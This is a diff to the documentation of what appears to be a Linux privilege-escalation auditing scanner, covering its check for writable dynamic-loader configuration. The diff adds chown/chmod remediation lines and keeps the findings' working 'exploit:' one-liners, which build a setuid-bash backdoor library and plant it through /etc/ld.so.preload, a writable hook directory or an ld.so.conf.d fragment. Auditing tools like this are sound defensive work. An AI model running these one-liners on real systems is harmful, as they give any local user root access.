@@ -68,7 +68,8 @@ Input — `/etc/ld.so.preload` at `0666 root:root`:
       severity: CRITICAL
       effect: run code as every user and as root, because the loader injects it into every dynamically linked process
       who:    any user on the system -> root
-      abuse:  printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; echo /tmp/hook.so >> /etc/ld.so.preload   # next sudo/su/cron runs it as root
+      abuse:  restrict write access: chown root:root /etc/ld.so.preload && chmod go-w /etc/ld.so.preload (or remove it)
+      exploit:  printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; echo /tmp/hook.so >> /etc/ld.so.preload   # next sudo/su/cron runs it as root
 ```
 
 ```text
@@ -79,7 +80,8 @@ true   T-10   Writable dynamic-loader config (ld.so.preload, ld.so.conf.d)
   T-10 /etc/ld.so.preload is writable by any user on the system (0666 root:root) -> run code as every user and as root, because the loader injects it into every dynamically linked process
   T-10 severity: CRITICAL
   T-10 who:     any user on the system -> root
-  T-10 abuse:   printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; echo /tmp/hook.so >> /etc/ld.so.preload   # next sudo/su/cron runs it as root
+  T-10 abuse:   restrict write access: chown root:root /etc/ld.so.preload && chmod go-w /etc/ld.so.preload (or remove it)
+  T-10 exploit:   printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; echo /tmp/hook.so >> /etc/ld.so.preload   # next sudo/su/cron runs it as root
        see docs/T-10-writable-ld-so-preload.md
 ```
 
@@ -94,7 +96,8 @@ which does not exist, with `/opt/hooks` at `0777 root:root`:
       severity: CRITICAL
       effect: holds the preloaded library /opt/hooks/agent.so, which can be added or replaced
       who:    any user on the system -> root
-      abuse:  printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /opt/hooks/agent.so
+      abuse:  restrict write access: chown root:root /opt/hooks && chmod go-w /opt/hooks (or remove it)
+      exploit:  printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /opt/hooks/agent.so
 ```
 
 ```text
@@ -105,14 +108,15 @@ true   T-10   Writable dynamic-loader config (ld.so.preload, ld.so.conf.d)
   T-10 /opt/hooks is writable by any user on the system (0777 root:root) -> holds the preloaded library /opt/hooks/agent.so, which can be added or replaced
   T-10 severity: CRITICAL
   T-10 who:     any user on the system -> root
-  T-10 abuse:   printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /opt/hooks/agent.so
+  T-10 abuse:   restrict write access: chown root:root /opt/hooks && chmod go-w /opt/hooks (or remove it)
+  T-10 exploit:   printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /opt/hooks/agent.so
        see docs/T-10-writable-ld-so-preload.md
 ```
 
 If the library **exists** and is writable, the finding names the `.so` instead:
 `[!] /usr/lib/rootcheck.so is writable by members of group shadow (0664 root:shadow)`,
 `effect: is preloaded by /etc/ld.so.preload, so replacing it runs code with the
-victim's privileges`, `abuse:  cp /tmp/hook.so /usr/lib/rootcheck.so   # replace the
+victim's privileges`, `exploit:  cp /tmp/hook.so /usr/lib/rootcheck.so   # replace the
 preloaded library` — and the directory is then not reported.
 
 ### (a3) Writable loader-config fragment
@@ -125,7 +129,8 @@ Input — `/etc/ld.so.conf.d/mylibs.conf` at `0666 root:root` listing `/opt/lib`
       severity: CRITICAL
       effect: is a dynamic-loader config; append a directory you control to the library search path
       who:    any user on the system -> root
-      abuse:  echo /tmp/evil >> /etc/ld.so.conf.d/mylibs.conf; mkdir -p /tmp/evil; printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /tmp/evil/   # then: ldconfig (root runs it, or it runs on boot)
+      abuse:  restrict write access: chown root:root /etc/ld.so.conf.d/mylibs.conf && chmod go-w /etc/ld.so.conf.d/mylibs.conf (or remove it)
+      exploit:  echo /tmp/evil >> /etc/ld.so.conf.d/mylibs.conf; mkdir -p /tmp/evil; printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /tmp/evil/   # then: ldconfig (root runs it, or it runs on boot)
 ```
 
 ```text
@@ -136,7 +141,8 @@ true   T-10   Writable dynamic-loader config (ld.so.preload, ld.so.conf.d)
   T-10 /etc/ld.so.conf.d/mylibs.conf is writable by any user on the system (0666 root:root) -> is a dynamic-loader config; append a directory you control to the library search path
   T-10 severity: CRITICAL
   T-10 who:     any user on the system -> root
-  T-10 abuse:   echo /tmp/evil >> /etc/ld.so.conf.d/mylibs.conf; mkdir -p /tmp/evil; printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /tmp/evil/   # then: ldconfig (root runs it, or it runs on boot)
+  T-10 abuse:   restrict write access: chown root:root /etc/ld.so.conf.d/mylibs.conf && chmod go-w /etc/ld.so.conf.d/mylibs.conf (or remove it)
+  T-10 exploit:   echo /tmp/evil >> /etc/ld.so.conf.d/mylibs.conf; mkdir -p /tmp/evil; printf '#include <stdlib.h>\n__attribute__((constructor)) void x(){setuid(0);system("cp /bin/bash /tmp/rb;chmod +s /tmp/rb");}' >/tmp/h.c && gcc -shared -fPIC -o /tmp/hook.so /tmp/h.c; cp /tmp/hook.so /tmp/evil/   # then: ldconfig (root runs it, or it runs on boot)
        see docs/T-10-writable-ld-so-preload.md
 ```
 
@@ -177,6 +183,11 @@ error  T-10   Writable dynamic-loader config (ld.so.preload, ld.so.conf.d)
 ```
 
 ## Confirm by hand
+
+The scanner prints a per-finding `confirm:` line: `namei -l <path>`, which lists the mode and
+owner of every component on the way to the target — confirming its writability and the
+searchability of each parent directory (reachability) in one command.
+
 
 ```sh
 ls -l /etc/ld.so.preload 2>/dev/null && cat /etc/ld.so.preload
